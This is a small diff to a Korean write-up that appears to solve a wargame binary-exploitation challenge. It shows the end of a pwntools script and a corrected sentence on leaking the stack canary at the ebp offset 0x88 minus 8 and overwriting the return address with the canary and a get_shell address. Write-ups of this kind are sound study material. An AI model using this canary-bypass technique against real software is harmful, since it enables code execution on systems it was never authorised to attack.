@@ -62,7 +62,8 @@ p.sendlineafter(b'Size : ', b'1000')
 p.sendlineafter(b'Name : ', payload)
 p.interactive()
 ```
-따라서 카나리 위치는 ebp 오프셋(0x88)에 -4가 아닌 -8로 계산하여 인덱스로 ㄴ
+따라서 카나리 위치는 ebp 오프셋(0x88)에 -4가 아닌 -8로 계산하여 인덱스로 카나리를 릭하고, 앞 버퍼와 edi 값에도 패딩 후 릭한 카나리와 get_shell 주소를 return 위치에 넣어서 코드를 실행하면
+<empty-block/>
 <empty-block/>
 <empty-block/>
 <empty-block/>
